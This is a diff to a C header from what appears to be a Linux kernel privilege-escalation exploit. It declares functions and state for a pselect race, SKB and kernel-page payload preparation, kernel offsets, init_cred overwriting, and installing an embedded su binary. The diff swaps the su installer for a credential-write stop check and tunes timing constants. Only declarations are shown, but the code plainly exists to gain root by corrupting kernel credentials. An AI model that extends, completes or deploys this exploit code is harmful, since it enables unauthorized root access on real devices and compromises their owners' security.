@@ -146,13 +146,18 @@
 #define PSELECT_ROUTE_NFDS 320
 #define PSELECT_CONSUMER_NICE 19
 #define PSELECT_CONSUMER_BURST_CALLS 1
+#define PSELECT_CONSUMER_SETTLE_USEC 250000
 #define PSELECT_ENTER_DELAY_USEC 50000
+#ifndef PSELECT_TIMEOUT_SEC
 #define PSELECT_TIMEOUT_SEC 0
+#endif
 #define PSELECT_TIMEOUT_USEC 200000
 #define SLIDE_PSELECT_TIMEOUT_SEC 1
 #define SLIDE_WAIT_SECONDS 2
 #define PSELECT_WRITE_SHAPE_DEFAULT 1
+#ifndef ROUTE_WAIT_SECONDS
 #define ROUTE_WAIT_SECONDS 1
+#endif
 #define EARLY_PIPE_PREPARE 0
 #define SLIDE_NFULNL_LOGGER \
   P0_DATA_ALIAS_CONST(SLIDE_NFULNL_LOGGER_IMAGE)
@@ -249,6 +254,7 @@ extern atomic_int punch_consume_go;
 extern atomic_int punch_consume_stop;
 extern atomic_int consumer_calls;
 extern atomic_int consumer_success;
+extern atomic_int consumer_inflight;
 extern atomic_int main_route_delay_usec;
 extern atomic_int cfi_stage_done;
 extern atomic_int pipe_prepare_request;
@@ -362,7 +368,7 @@ extern struct root_shared *root_shared;
 extern int memfd_leak;
 
 int run_exploit(int argc, char **argv);
-int install_embedded_su(pid_t *daemon_pid);
+int should_stop_cred_write(void);
 int install_embedded_wallpaper(void);
 void read_first_line(const char *path, char *buf, size_t len);
 void log_startup_context(void);
@@ -373,8 +379,6 @@ extern uint64_t p0_kernel_phys_load;
 extern uintptr_t g_init_cred_image;
 struct kernel_offsets;
 extern const struct kernel_offsets *active_offsets;
-int env_flag(const char *name, int def);
-int env_int_range(const char *name, int def, int min, int max);
 long futex_op(
     uint32_t *uaddr, int op, uint32_t val,
     const struct timespec *timeout, uint32_t *uaddr2, uint32_t val3);
@@ -418,7 +422,7 @@ void close_ctx_memfds(struct mm_ctx *ctx);
 void free_ctx_storage(struct mm_ctx *ctx);
 void cleanup_page_prepare_state(void);
 int clone_memfd(void);
-void prepare_ctxs(void);
+void prepare_ctxs(int payload_mode);
 int prepare_skb_payload(uintptr_t base, int payload_mode);
 uintptr_t prepare_kernel_page(int payload_mode);
 uintptr_t prepare_good_kernel_page(int payload_mode);
@@ -430,7 +434,7 @@ void open_selected_fds(
 void prepare_pselect_fdsets(fd_set *in, fd_set *out, fd_set *ex);
 void do_pselect_fake_lock_route(void);
 void reset_main_route_state(void);
-void run_main_route_threads(void);
+int run_main_route_threads(void);
 
 int slide_pselect_words_per_set(void);
 int slide_pselect_global_word(int waiter_word);
